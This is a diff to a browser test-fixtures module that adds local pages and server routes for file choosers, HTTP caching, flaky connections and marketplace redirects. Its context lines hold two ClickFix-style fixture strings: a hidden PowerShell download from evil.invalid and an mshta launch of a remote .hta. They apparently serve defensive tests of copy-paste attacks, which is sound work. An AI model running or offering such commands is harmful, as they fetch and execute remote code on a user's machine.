@@ -63,6 +63,19 @@ export const clickfixHidden = 'powershell -w hidden -c "iwr http://evil.invalid/
 export const clickfixDecoy = "cmd /c start mshta https://evil.invalid/v.hta & :: I am not a robot";
 
 // ---------------------------------------------------------------- fixtures
+// File choosers (checks/files.mjs): each input records its events and the files it got.
+const filesPage = `<!doctype html><title>Fixture Files</title>
+    <input id=one type=file accept=".txt,image/png"><input id=many type=file multiple>
+    <input id=other type=file><input id=folder type=file webkitdirectory>
+    <script>window.events = [];
+    for (const input of document.querySelectorAll("input")) {
+      input.addEventListener("cancel", () => events.push(input.id + ":cancel"));
+      input.addEventListener("change", async () => {
+        const files = await Promise.all([...input.files].map(async (f) => f.name + "=" + await f.text()));
+        events.push(input.id + ":change:" + files.join("|"));
+      });
+    }</script>`;
+
 const pages = {
   "/one.html": "<!doctype html><title>Fixture One</title><p>one</p>",
   // A fake check that copies a disguised command (two ways), and a page that copies an
@@ -77,7 +90,11 @@ const pages = {
       window.__done = document.execCommand("copy") ? "event" : "refused";
     };</script>`,
   "/two.html": "<!doctype html><title>Fixture Two</title><p>two</p>",
+  "/cached.html": `<!doctype html><title>Fixture Cached</title><script src="/cached.js"></script>`,
   "/form.html": "<!doctype html><title>Fixture Form</title><input id=f>",
+  // File choosers (checks/files.mjs), the second for a private tab.
+  "/files.html": filesPage,
+  "/files-private.html": filesPage,
   "/find.html": "<!doctype html><title>Fixture Find</title><p>needle hay needle hay needle</p>",
   // Reports in its title whether the seeded list's ping was blocked and which cosmetic
   // fixture elements are shown, for tabs whose pages DevTools may not list.
@@ -136,6 +153,12 @@ function filterList() {
   for (let i = 0; i < 120; i++) rules.push(`||e2e-padding-${i}.invalid^`);
   return rules.join("\n") + "\n";
 }
+/** How often `/cached.js` was fetched. */
+export const cachedScript = { requests: 0 };
+
+/** The `/flaky.html` queries that fail for now (see the server). */
+export const flakyDown = new Set();
+
 export const server = createServer((req, res) => {
   // Sessions: /set-cookie?k=v sets cookie k=v; /echo?tag shows the cookies it was sent
   // in its title, so each tab's cookie jar can be read from the UI state.
@@ -347,8 +370,29 @@ export const server = createServer((req, res) => {
       "3 0 obj<</Type/Page/Parent 2 0 R/MediaBox[0 0 200 200]>>endobj\ntrailer<</Root 1 0 R>>\n%%EOF\n");
     return;
   }
+  if (path === "/cached.js") {
+    // A script the HTTP cache may keep for an hour: a reload uses the kept copy, a
+    // reload that bypasses the cache fetches it again.
+    cachedScript.requests++;
+    res.writeHead(200, { "content-type": "text/javascript", "cache-control": "max-age=3600" });
+    res.end("window.cachedScriptRan = true;");
+    return;
+  }
+  if (path === "/flaky.html") {
+    // While its query is in `flakyDown`, the connection closes without an answer, as a
+    // site that is down for a moment.
+    if (flakyDown.has(query)) {
+      req.socket.destroy();
+      return;
+    }
+    res.writeHead(200, { "content-type": "text/html", "cache-control": "no-store" });
+    res.end("<!doctype html><title>Fixture Flaky</title><p>back</p>");
+    return;
+  }
   const body = pages[req.url];
-  res.writeHead(body ? 200 : 404, { "content-type": "text/html" });
+  // Accept-CH makes Chromium record the site's client hints in Preferences, which the
+  // shutdown checks look for.
+  res.writeHead(body ? 200 : 404, { "content-type": "text/html", "accept-ch": "Sec-CH-UA-Model" });
   res.end(body ?? "not found");
 });
 /** The fixture server's address (127.0.0.1), set by `startFixtures`. */
@@ -366,8 +410,9 @@ export let loginUrl = null;
 export const suggestLog = [];
 // A plugin marketplace served from a directory under /marketplace/ on the HTTPS server
 // (the marketplace checks build it with devkit), with each request logged. `overrides`
-// serves other bytes for a file, as a host serving an old or forged copy would.
-export const marketplace = { dir: null, log: [], overrides: new Map() };
+// serves other bytes for a file, as a host serving an old or forged copy would;
+// `redirects` answers a file with a redirect to another path under /marketplace/.
+export const marketplace = { dir: null, log: [], overrides: new Map(), redirects: new Map() };
 const escapeHtml = (t) => t.replace(/[&<>"']/g, (c) => `&#${c.charCodeAt(0)};`);
 let certDir = null;
 export let secure = null;
@@ -396,6 +441,11 @@ export async function startFixtures() {
       if (url.pathname.startsWith("/marketplace/")) {
         const path = url.pathname.slice("/marketplace/".length);
         marketplace.log.push({ path, headers: req.headers });
+        if (marketplace.redirects.has(path)) {
+          res.writeHead(302, { location: `/marketplace/${marketplace.redirects.get(path)}` });
+          res.end();
+          return;
+        }
         const segments = path.split("/");
         let body = marketplace.overrides.get(path) ?? null;
         if (!body && marketplace.dir && path && segments.every((s) => s && s !== "." && s !== "..")) {
@@ -453,6 +503,9 @@ export function seedProfile(profile) {
   writeFileSync(join(profile, "settings.json"), JSON.stringify({
     containers: [{ id: 7, name: "Bank", color: "green", keyring: lockedKeyring }],
     deleted_containers: [99],
+    // On by default; off here so that no check sends what it types to a real search
+    // engine. The suggestion check turns them on against its own engine.
+    remote_suggestions: false,
   }));
   mkdirSync(join(profile, "container-99"));
   writeFileSync(join(profile, "container-99", "Cookies"), "cookies of a deleted container");
